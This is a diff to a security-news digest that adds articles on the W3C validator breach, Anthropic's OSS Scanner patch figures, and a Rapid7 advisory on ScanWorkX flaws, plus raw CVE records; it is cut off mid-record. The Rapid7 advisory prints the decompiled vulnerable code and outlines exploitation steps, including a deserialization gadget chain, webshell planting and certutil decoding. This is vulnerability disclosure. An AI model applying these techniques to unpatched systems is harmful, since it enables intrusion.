@@ -1,8 +1,254 @@
-# CI Overwatch digest: 2026-12-22 21:51 PHT
-279 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-23 04:22 PHT
+472 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Vulnerabilities & Patching (279)
+## Vulnerabilities & Patching (472)
+### [Zero-Click RCE Chain Opens Devices to Takeover via Google Messages](https://www.darkreading.com/mobile-security/zero-click-rce-chain-devices-takeover-google-messages)
+2026-12-22 · Dark Reading
+Evidence: press · single source · no text
+
+### [There’s Good News and Bad News in Anthropic’s New Open-Source Patch Report](https://www.wired.com/story/theres-good-news-and-bad-news-in-anthropics-new-open-source-patch-report/)
+2026-12-22 · Wired Security · Anthropic
+Evidence: press · single source · full text
+
+> Between the launch of OSS Scanner in October and December 15, the project has enrolled 594 open-source projects and sent them 85,077 vulnerability reports, of which 25 percent...
+
+Anthropic said on Tuesday that its free, opt-in tool OSS Scanner has not only been helping open-source software projects find important flaws in their code, but has also been proving its ability to propose effective patches, potentially helping to close a crucial gap in software defense.
+
+The new statistics, which provide insight into a high-stakes melee playing out across all types of software development, illustrate both progress and the reality of ongoing limitations as software makers work to triage bug reports.
+
+Between the launch of OSS Scanner in October and December 15, the project has enrolled 594 open-source projects and sent them 85,077 vulnerability reports, of which 25 percent (or 21,337) have been patched so far, according to Anthropic. Out of the 85,000 findings, 14 percent (or 12,253 reports) were rated high or critical severity, and the company says maintainers have patched 36 percent of these so far. In other words, open-source developers participating in the program are prioritizing fixes for the most critical vulnerabilities, but still less than half of the findings are being patched.
+
+It’s not all bad. Of the 85,077 vulnerability reports since October, Anthropic says that 84 percent of them (71,199 bug reports) were delivered to maintainers with at least one proposed patch that had been generated and vetted by Claude. Reports that included a proposed patch were about 40 percent more likely to be fixed within two weeks than those in the same batch of findings without a suggested patch.
+
+“Models are getting better at finding vulnerabilities, and now at writing the patches too, so our priority is getting fixes to open-source maintainers before attackers have the same capabilities,” Ben Mann, a cofounder of Anthropic, tells WIRED. “They've patched more than 21,000 issues in two months, often with small volunteer teams. There's still a lot left to fix, but I think that's an early, promising sign that defenders can keep up.”
+
+While it’s possible that some flaws are going unpatched because maintainers concluded that OSS Scanner reports were invalid, Anthropic says that a third-party spot check of the tool's findings found that 99 percent of its critical- and high-severity discoveries were valid and not duplicative of known bugs, as were 94 percent of medium-severity findings.
+
+Over the last year, AI tools have fueled an explosion in the discovery of exploitable software vulnerabilities—a shift that has been a boon for malicious attackers and a fraught opportunity for defenders. Being able to find vulnerabilities more quickly means that software developers and cybersecurity professionals can work to get ahead of attackers and plug holes before they cause problems.
+
+### [Hacker Breaches W3C via Critical HTML Validator Flaw, Steals Account Password Hashes](https://thehackernews.com/2026/12/hacker-breaches-w3c-via-critical-html.html)
+2026-12-22 · The Hacker News
+Evidence: press · single source · full text
+
+> Its maintainers released a fix today and told anyone running the checker as a web service to upgrade and to look for signs that their own servers were attacked
+
+The World Wide Web Consortium (W3C), the web standards organization, has reset every account password after an attacker broke into its network through its public HTML validator and copied its store of hashed account passwords, the organization said yesterday.
+
+The attacker got in late last week and moved through internal systems for 32 hours before being cut off.
+
+The attacker also read or copied several staff and board mailboxes, and member records, internal documents, and source code were within reach.
+
+The flaw is in the Nu HTML Checker, the open-source software behind the validator, which organizations can also run as their own web service.
+
+Its maintainers released a fix today and told anyone running the checker as a web service to upgrade and to look for signs that their own servers were attacked.
+
+The flaw lets anyone who can send requests to a checker running as a web service run commands on the server, with no login or user interaction needed, the maintainers said in their security advisory. They rate it critical, with a CVSS score of 9.8. The flaw is tracked as GHSA-h42g-x9f9-rgvr and has no CVE identifier.
+
+The fix is in version 26.12.22. Running commands needs a Saxon build that allows its Java extension calls: the Saxon 9.1 bundled in vnu.jar, vnu.war, the npm package and the Docker image does, and so do the Saxon-PE and Saxon-EE editions. The Maven artifact comes with Saxon-HE, which refuses those calls, so an attacker there can read files on the server but not run commands.
+
+The attacker used the flaw to run commands on the validator's servers, then moved deeper with SSH keys and system passwords found along the way, including credentials the configuration and backup systems rely on, the organization said in its incident report.
+
+That gave the attacker read access to many of its servers, its configuration management system and its source code repositories. An alert about an access token the organization had not created led to the discovery the next day, and the attacker's access was cut off that same day.
+
+The copied directory is the one that stores account credentials, and the organization has not said how many password hashes it held. "Passwords are not stored in plain text, but hashes can be attacked offline," the report says.
+
+The attacker searched the stolen mail for payment, banking and cryptocurrency terms, which the organization takes as a sign of a financial motive. Some of the messages relate to invoices and bank transfers, as does ordinary business mail. The organization has found no evidence to date that this information has been misused.
+
+Everything the attacker could read is treated as exposed: internal databases holding member and participant records; internal documents and support tickets, some of which are restricted to members and the board; source code; configuration; and the credentials that its servers use to communicate securely with each other.
+
+The organization verified that its specifications and published documents were unchanged and found no evidence that the attacker sent email from its systems.
+
+Every account holder now needs a new password. The organization recommends:
+
+Set a new password through the account recovery page, and change it on any other service where it was reused.
+
+Confirm any message that appears to come from the organization and asks for an urgent payment or new bank details through a channel you already trust.
+
+Watch for phishing that quotes real conversations: the organization never asks for a password by email.
+
+"The attack spread because a single compromised public service could reach too much of our internal network, and because some long-standing credentials gave broad access," the report says.
+
+In response, every credential its systems use is being replaced, from database passwords to TLS certificates, and the affected servers have been cleaned or rebuilt. The organization plans to isolate services that process content from the internet, harden its backup and configuration systems, move secrets into a dedicated secrets manager and add alerting that catches unusual activity within minutes.
+
+The validator and five other checking services remain offline, according to their service status pages. The validator will stay down until the fix is in place and the service runs in a more isolated environment.
+
+What Self-Hosted Checker Operators Should Do
+
+The flaw that let the attacker into W3C comes down to how the checker service handled schemas, the rule files it checks documents against. The service fetched and compiled any schema a request named.
+
+A Schematron schema could then call Java functions through the bundled Saxon component, including the function that runs system commands, and could also read files on the server, the advisory says.
+
+Version 26.12.22 closes the route: the service now accepts only the schemas it loads at startup from its presets file and its built-in checkers, Schematron support has been removed, and Saxon is no longer bundled or declared as a dependency.
+
+Exposure before the fix depends on how the checker runs:
+
+Deployment
+
+Exposure before 26.12.22
+
+Action
+
+Web service run from vnu.jar, vnu.war, the npm vnu-jar package or the Docker image
+
+Command execution and file reads by anyone who can send requests
+
+Upgrade to 26.12.22 or later and investigate past exposure
+
+Service built on the Maven artifact nu.validator:validator with its declared Saxon-HE
+
+File reads remain possible, command execution is refused
+
+Upgrade, and work out which files the service account could read
+
+Command-line checker with operator-supplied input
+
+Not affected by itself
+
+Check for wrappers that pass untrusted schema URLs to the CLI or to SimpleDocumentValidator
+
+Operators who cannot upgrade yet should keep untrusted clients away from the service, or put a reverse proxy in front of it that rejects any request whose schema or preset parameter is not exactly a value from the presets file. The filter has to cover POST bodies as well as query strings, because the checker's own form sends both parameters as multipart form data.
+
+"Treat a server that's been reachable this way as possibly compromised," the maintainers wrote. They advise checking access logs for schema or preset values not from the presets file, and rotating every credential that the checker's user account can read.
+
+POST bodies do not appear in most access logs, so a clean log search does not rule out an attack. The checker also fetches whatever URL it is given by design, so it should not be able to reach internal services at all.
+
+The fixed packages were published to npm and Maven Central today, according to registry records.
+
+The organization has not said how many accounts, mailboxes, or records are affected, nor who was behind the intrusion. A fuller report is promised once the investigation is complete.
+
+### [CVE-2026-113805, CVE-2026-113806, CVE-2026-113807: Cloud Inventory / ScanWorkX / Multiple CVEs](https://www.rapid7.com/blog/post/ve-cve-2026-113805-cve-2026-113806-cve-2026-113807-cloud-inventory-scanworkx)
+2026-12-22 · Rapid7 Blog · Rapid7
+Evidence: first-party · single source · full text
+
+> Impact The main deserialization vulnerability allows for an unauthenticated attacker to submit a crafted packet to the ScanWorkX service running on port 20001 to trigger code...
+
+Overview
+
+While performing continuous red-teaming exercises through Vector Command, Rapid7 Intelligence discovered three vulnerabilities in the ScanWorkX software: an unauthenticated deserialization leading to RCE, an unauthenticated arbitrary file write, and an unauthenticated directory read.
+
+Product description
+
+ScanWorkX is a barcode-driven warehouse solution to help facilitate production picking operations.
+
+Impact
+
+The main deserialization vulnerability allows for an unauthenticated attacker to submit a crafted packet to the ScanWorkX service running on port 20001 to trigger code execution in the context of the service account running the ScanWorkX service on the host. Additionally, the file write vulnerability allows an unauthenticated attacker to write any arbitrary file type to the server. The directory read also allows unauthenticated attackers to list directory contents on the server.
+
+Credit
+
+This vulnerability was discovered by Jared Carpenter, Security Consultant at Rapid7, and is being disclosed in accordance with Rapid7's vulnerability disclosure policy.
+
+Technical analysis
+
+CVE-2026-113805: Deserialization via ‘GetLabelArchive’ function leading to potential RCE
+
+Root cause: The <LabelArchive> handler deserializes attacker-controlled bytes with BinaryFormatter, an inherently unsafe serializer, with no type restriction and no authentication. The dispatcher routes to it by element name alone, so the sink is pre-authentication.
+
+Relevant decompiled code
+
+A crafted XML document structure can be submitted to the ScanWorkX service running on port 20001. A user can include a serialized payload in the XML document’s body targeting the label archive loading functionality. The submitted XML document containing the serialized payload flows through three functions across two assemblies: the network dispatcher in Listener.dll, and the archive loader plus its deserialization helper in AXInterface.dll. Each is shown separately below.
+
+1. Listener.dll — NetworkListener.Listener.GetLabelArchive(XmlDocument)
+
+private XmlDocument GetLabelArchive(XmlDocument requestDoc) { XmlElement xmlElement = requestDoc.GetElementsByTagName("LabelArchive")[0] as XmlElement; // [1] SerializeLabelData serializeLabelData = LabelArchive.Load(xmlElement.InnerText); // [2] return requestDoc; }
+
+At [1], the handler pulls the attacker-supplied inner text of the <LabelArchive> element straight out of the request. At [2], it passes that text into LabelArchive.Load.
+
+2. AXInterface.dll — AXInterface.LabelArchive.Load(string)
+
+public static SerializeLabelData Load(string serializedData) // [3] { return (SerializeLabelData)StringToObject(serializedData); }
+
+At [3], Load is a thin pass-through. It forwards the attacker string directly to StringToObject and casts the result, adding no validation of its own.
+
+3. AXInterface.dll — AXInterface.LabelArchive.StringToObject(string)
+
+public static object StringToObject(string base64EncodedValue) { byte[] array = Convert.FromBase64String(base64EncodedValue); // [4] using MemoryStream memoryStream = new MemoryStream(array, 0, array.Length); memoryStream.Write(array, 0, array.Length); memoryStream.Position = 0L; return new BinaryFormatter().Deserialize(memoryStream); // [5] <-- SINK }
+
+At [4], StringToObject base64-decodes the attacker string into a byte array and wraps it in a MemoryStream. At [5], those attacker-controlled bytes are handed to BinaryFormatter().Deserialize with no SerializationBinder or type restriction. The object graph is instantiated from attacker data, triggering a gadget chain and remote code execution as the service account.
+
+Vulnerability flow below:
+
+CVE-2026-113806: Arbitrary file write via ‘DropLabelFile’ function
+
+Root cause: The <DropLabel> handler writes a file to a fully attacker-controlled path with fully attacker-controlled contents, with no authentication and no validation or canonicalization of the destination path (no base-directory restriction, no traversal check, no extension enforcement).
+
+Relevant decompiled code
+
+// NetworkListener.Listener.DropLabelFile(XmlDocument) string innerText = (requestDoc.GetElementsByTagName("DropLabel")[0] as XmlElement).InnerText; // [1] string[] contents = (requestDoc.GetElementsByTagName("Contents")[0] as XmlElement) .InnerText.Split('\n'); // [2] File.WriteAllLines(innerText, contents); // [3] bool created = File.Exists(innerText); // [4] // response reflects "Label drop file created" / "Error in label drop file creation"
+
+At [1], the handler reads the destination path verbatim from the <DropLabel> element, the full path and filename are attacker-controlled, with no directory prefix or extension forced by the server. At [2], it reads the <Contents> element and splits it on \n to form the file body. At [3], File.WriteAllLines writes that body to the attacker-supplied path (the sink) with no path validation. At [4], the handler calls File.Exists on the same path and reflects the result back to the client ("Label drop file created" / "Error in label drop file creation"), giving the attacker direct success/failure feedback.
+
+Content-fidelity note: the Split(\n\) at [2] combined with File.WriteAllLines at [3] re-joins lines with CRLF and appends a trailing newline, and the XML/UTF-8 transport cannot carry raw binary; this is therefore a reliable arbitrary text-file write, not a byte-exact binary write.
+
+Vulnerability flow below:
+
+CVE-2026-113807 - Directory Listing via ‘GetIconFiles’ Function
+
+Root cause: The <GetIconFiles> handler lists a fully attacker-controlled directory and returns the file names to an unauthenticated client, with no authentication and no restriction on which directory may be listed.
+
+Relevant decompiled code
+
+private XmlDocument GetIconFiles(XmlDocument requestDoc) { XmlElement xmlElement = requestDoc.GetElementsByTagName("GetIconFiles")[0] as XmlElement; string innerText = xmlElement.FirstChild.InnerText; // [1] attacker path if (!string.IsNullOrEmpty(innerText) && Directory.Exists(innerText)) // [2] existence oracle { string[] files = Directory.GetFiles(innerText); // [3] enumerates files string innerText2 = string.Join(";", list); // [4] names joined into response xmlElement.InnerText = innerText2; } return requestDoc; }
+
+At [1], the handler reads the attacker-supplied directory path from the first child of the <GetIconFiles> element. At [2] it guards the listing on Directory.Exists, and because the element's inner text is only rewritten when that check is true, this branch doubles as an existence oracle for arbitrary paths. At [3], Directory.GetFiles enumerates the top-level files of the attacker-chosen directory. At [4], each entry is reduced to its filename and the names are joined with ; into the response, disclosing the directory listing to an unauthenticated client.
+
+Vulnerability flow below:
+
+Exploitation
+
+Deserialization exploitation
+
+Exploitation technique: Unauthenticated .NET BinaryFormatter deserialization using a public gadget chain (for example, ysoserial.net TypeConfuseDelegate) delivered base64-encoded in the <LabelArchive> element.
+
+Leveraged or bypassed mitigations: No type filtering (SerializationBinder), no authentication, and no exception handling on the path; the sink is reached directly. Reliability note: many gadgets throw after the side effect fires, so a dropped connection is expected and not a failure; confirm out-of-band.
+
+Proof-of-Concept: deserialization.py
+
+First, a ysoserial serialized payload is crafted to perform a nslookup command to a Collaborator URL.
+
+Using the crafted exploit with the serialized payload targets the vulnerable functionality:
+
+And as a result, the nslookup command successfully executes.
+
+FileWrite exploitation
+
+Exploitation technique: Single unauthenticated request supplying an absolute destination path (<DropLabel>) and text body (<Contents>); the service writes the file. Useful for planting a webshell in a web root, dropping a script into a startup or scheduled-task location, or overwriting an existing file. To obtain a native binary on disk, upload base64 text and decode server-side (for example via the deserialization RCE running certutil -decode).
+
+Leveraged or bypassed mitigations: No authentication, no path canonicalization, no base-directory restriction, no traversal checks, and no extension checks. Constraint: text-only.
+
+Proof-of-Concept: file_write.py
+
+Using the developed exploit, the crafted XML body targets the DropLabel functionality to write content to a new file on the ScanWorkX host:
+
+And upon execution, the file is successfully dropped on the targeted ScanWorkX host:
+
+DirRead exploitation
+
+Exploitation technique: Single unauthenticated request supplying a target directory (<GetIconFiles><Dir>); the service returns file names. Used for pre-auth reconnaissance and as a path-existence oracle (and as an out-of-band confirmation channel for the file-write and RCE findings).
+
+Leveraged or bypassed mitigations: No authentication and no restriction on the directory listed. Constraint: returns top-level file names only (no subdirectories, no recursion, no file contents).
+
+Proof-of-Concept: dir_list.py
+
+Using the developed exploit the crafted XML body targets the GetIconFiles functionality to list the files in a targeted directory on the ScanWorkX host.
+
+Remediation
+
+Apply the patch released by ScanWorkX in coordination with this disclosure.
+
+Disclosure timeline
+
+July 2026: Issue discovered by Rapid7
+
+August 31, 2026: Initial disclosure to Cloud Inventory
+
+August 31, 2026: Details provided to Cloud Inventory
+
+October 23, 2026: Cloud Inventory confirmed they could reproduce issue(s)
+
+December 22, 2026: Public disclosure via publication of this blog post
+
 ### [OpenAI’s New GPT-6.2 Cyber Finds and Patches Flaws Without Source Code](https://www.securityweek.com/openais-new-gpt-6-2-cyber-finds-and-patches-flaws-without-source-code/)
 2026-12-22 · SecurityWeek
 Evidence: press · 2 sources · full text
@@ -672,6 +918,22 @@ Self-hosted customers should treat ServiceNow like any internet-facing edge devi
 Enterprises should also plan for the sandbox to fail. That means limiting what an instance can reach once it is compromised, and giving each integration credential only the access it needs. Also, scope MID Servers to just the systems they serve, rather than the whole network. Finally, monitor for activity no one scheduled, such as the creation of new administrator accounts, new or changed scripts, or unexpected outbound connections.
 
 “Then ask every platform vendor the same question: What happens when the sandbox breaks?” Dickson said.
+
+### [(CISA) CVE-2026-145459 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-145459)
+2026-12-22 · CIRCL KEV (exploited CVEs)
+Evidence: first-party · single source · full text
+
+> Apple is aware of a report that this issue may have been exploited in an extremely sophisticated attack against specific targeted individuals on versions of iOS before iOS 27
+
+{ "containers": { "adp": [ { "metrics": [ { "cvssV3_1": { "attackComplexity": "HIGH", "attackVector": "LOCAL", "availabilityImpact": "HIGH", "baseScore": 7, "baseSeverity": "HIGH", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "REQUIRED", "vectorString": "CVSS:3.1/AV:L/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H", "version": "3.1" } }, { "other": { "content": { "id": "CVE-2026-145459", "options": [ { "Exploitation": "active" }, { "Automatable": "no" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-22T18:42:04.894766Z", "version": "2.0.3" }, "type": "ssvc" } } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "CWE-89 Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-22T18:43:11.841Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "references": [ { "tags": [ "government-resource" ], "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-145459" } ], "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "product": "iOS and iPadOS", "vendor": "Apple", "versions": [ { "lessThan": "27.3.1", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "descriptions": [ { "lang": "en", "value": "The issue was addressed by restricting folders where SQLite databases are processed during backup. This issue is fixed in iOS 27.3.1 and iPadOS 27.3.1. Processing a maliciously crafted SQLite database may lead to arbitrary code execution. Apple is aware of a report that this issue may have been exploited in an extremely sophisticated attack against specific targeted individuals on versions of iOS before iOS 27.3." } ], "problemTypes": [ { "descriptions": [ { "description": "Processing a maliciously crafted SQLite database may lead to arbitrary code execution. Apple is aware of a report that this issue may have been exploited in an extremely sophisticated attack against specific targeted individuals on versions of iOS before iOS 27.3.", "lang": "en" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T20:46:03.450Z", "orgId": "286789f9-fbc2-4510-9f9a-43facdede74c", "shortName": "apple" }, "references": [ { "url": "https://support.apple.com/en-us/150281" } ] } }, "cveMetadata": { "assignerOrgId": "286789f9-fbc2-4510-9f9a-43facdede74c", "assignerShortName": "apple", "cveId": "CVE-2026-145459", "datePublished": "2026-12-21T20:46:03.450Z", "dateReserved": "2026-12-04T21:20:14.124Z", "dateUpdated": "2026-12-22T18:43:11.841Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-145459", "date": "2026-12-22", "epss": "0.00355", "percentile": "0.30893" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "product": "iOS and iPadOS", "vendor": "Apple", "versions": [ { "lessThan": "27.3.1", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "product-security@apple.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "The issue was addressed by restricting folders where SQLite databases are processed during backup. This issue is fixed in iOS 27.3.1 and iPadOS 27.3.1. Processing a maliciously crafted SQLite database may lead to arbitrary code execution. Apple is aware of a report that this issue may have been exploited in an extremely sophisticated attack against specific targeted individuals on versions of iOS before iOS 27.3." } ], "id": "CVE-2026-145459", "lastModified": "2026-12-22T19:18:27.500", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "HIGH", "attackVector": "LOCAL", "availabilityImpact": "HIGH", "baseScore": 7.0, "baseSeverity": "HIGH", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "REQUIRED", "vectorString": "CVSS:3.1/AV:L/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 1.0, "impactScore": 5.9, "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-145459", "options": [ { "exploitation": "active" }, { "automatable": "no" }, { "technicalImpact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-22T18:42:04.894766Z", "version": "2.0.3" } } ] }, "published": "2026-12-21T21:18:02.827", "references": [ { "source": "product-security@apple.com", "url": "https://support.apple.com/en-us/150281" }, { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2026-145459" } ], "sourceIdentifier": "product-security@apple.com", "vulnStatus": "Undergoing Analysis", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-89" } ], "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "cvssV3_1": { "attackComplexity": "HIGH", "attackVector": "LOCAL", "availabilityImpact": "HIGH", "baseScore": 7, "baseSeverity": "HIGH", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "REQUIRED", "vectorString": "CVSS:3.1/AV:L/AC:H/PR:N/UI:R/S:U/C:H/I:H/A:H", "version": "3.1" } }, { "other": { "content": { "id": "CVE-2026-145459", "options": [ { "Exploitation": "none" }, { "Automatable": "no" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-21T21:01:10.474249Z", "version": "2.0.3" }, "type": "ssvc" } } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "CWE-89 Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T21:01:57.518Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "product": "iOS and iPadOS", "vendor": "Apple", "versions": [ { "lessThan": "27.3.1", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "descriptions": [ { "lang": "en", "value": "The issue was addressed by restricting folders where SQLite databases are processed during backup. This issue is fixed in iOS 27.3.1 and iPadOS 27.3.1. Processing a maliciously crafted SQLite database may lead to arbitrary code execution. Apple is aware of a report that this issue may have been exploited in an extremely sophisticated attack against specific targeted individuals on versions of iOS before iOS 27.3." } ], "problemTypes": [ { "descriptions": [ { "description": "Processing a maliciously crafted SQLite database may lead to arbitrary code execution. Apple is aware of a report that this issue may have been exploited in an extremely sophisticated attack against specific targeted individuals on versions of iOS before iOS 27.3.", "lang": "en" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T20:46:03.450Z", "orgId": "286789f9-fbc2-4510-9f9a-43facdede74c", "shortName": "apple" }, "references": [ { "url": "https://support.apple.com/en-us/150281" } ] } }, "cveMetadata": { "assignerOrgId": "286789f9-fbc2-4510-9f9a-43facdede74c", "assignerShortName": "apple", "cveId": "CVE-2026-145459", "datePublished": "2026-12-21T20:46:03.450Z", "dateReserved": "2026-12-04T21:20:14.124Z", "dateUpdated": "2026-12-22T04:56:38.620Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
+
+### [(CISA) CVE-2026-138442 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-138442)
+2026-12-22 · CIRCL KEV (exploited CVEs)
+Evidence: first-party · single source · full text
+
+> ServiceNow detected limited exploitation of this vulnerability prior to remediation, and customers identified as affected were notified directly
+
+{ "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-138442", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-18T18:17:54.210339Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-18T18:20:00.803Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "defaultStatus": "unaffected", "product": "ServiceNow AI Platform", "vendor": "ServiceNow", "versions": [ { "lessThan": "Yokohama Patch 13 Hot Fix 5a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 10 Hot Fix 4b", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 12", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 12a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 13", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 5", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 5a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 6", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 7", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 8", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Brazil Patch 1", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Brazil Patch 2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "ServiceNow has remediated a sandbox escape security issue that was identified in the ServiceNow AI Platform. This issue could enable an unauthenticated user to bypass script sandbox restrictions and execute arbitrary code on the affected instance.\u003cspan\u003e\u0026nbsp;\u003c/span\u003e\u003cbr\u003e \u003cbr\u003eServiceNow deployed an update to hosted instances, and provided the update to our partners and self-hosted customers. ServiceNow detected limited exploitation of this vulnerability prior to remediation, and customers identified as affected were notified directly. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so.\u0026nbsp;" } ], "value": "ServiceNow has remediated a sandbox escape security issue that was identified in the ServiceNow AI Platform. This issue could enable an unauthenticated user to bypass script sandbox restrictions and execute arbitrary code on the affected instance.\u00a0\n \nServiceNow deployed an update to hosted instances, and provided the update to our partners and self-hosted customers. ServiceNow detected limited exploitation of this vulnerability prior to remediation, and customers identified as affected were notified directly. We recommend customers promptly apply appropriate updates or upgrade to a patched release if they have not already done so." } ], "metrics": [ { "cvssV4_0": { "Automatable": "NOT_DEFINED", "Recovery": "NOT_DEFINED", "Safety": "NOT_DEFINED", "attackComplexity": "LOW", "attackRequirements": "NONE", "attackVector": "NETWORK", "baseScore": 9.3, "baseSeverity": "CRITICAL", "exploitMaturity": "NOT_DEFINED", "privilegesRequired": "NONE", "providerUrgency": "NOT_DEFINED", "subAvailabilityImpact": "NONE", "subConfidentialityImpact": "NONE", "subIntegrityImpact": "NONE", "userInteraction": "NONE", "valueDensity": "NOT_DEFINED", "vectorString": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N", "version": "4.0", "vulnAvailabilityImpact": "HIGH", "vulnConfidentialityImpact": "HIGH", "vulnIntegrityImpact": "HIGH", "vulnerabilityResponseEffort": "NOT_DEFINED" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-470", "description": "CWE-470 Use of Externally-Controlled Input to Select Classes or Code (\u0027Unsafe Reflection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-17T19:46:43.482Z", "orgId": "303448ea-6ef3-4077-ad29-5c9bf253c375", "shortName": "SN" }, "references": [ { "url": "https://support.servicenow.com/kb?id=kb_article_view\u0026sysparm_article=KB3241765" } ], "source": { "discovery": "UNKNOWN" }, "title": "Unauthenticated Sandbox Escape in ServiceNow AI Platform", "x_generator": { "engine": "Vulnogram 1.0.5" } } }, "cveMetadata": { "assignerOrgId": "303448ea-6ef3-4077-ad29-5c9bf253c375", "assignerShortName": "SN", "cveId": "CVE-2026-138442", "datePublished": "2026-12-17T19:46:43.482Z", "dateReserved": "2026-11-29T21:11:06.033Z", "dateUpdated": "2026-12-18T18:20:00.803Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-138442", "date": "2026-12-18", "epss": "0.00624", "percentile": "0.51591" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "defaultStatus": "unaffected", "product": "ServiceNow AI Platform", "vendor": "ServiceNow", "versions": [ { "lessThan": "Yokohama Patch 13 Hot Fix 5a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 10 Hot Fix 4b", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 12", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 12a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Zurich Patch 13", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 5", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 5a", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 6", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 7", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Australia Patch 8", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Brazil Patch 1", "status": "affected", "version": "0", "versionType": "custom" }, { "lessThan": "Brazil Patch 2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "psirt@servicenow.com" } ], "cveTags": [], "descriptions": 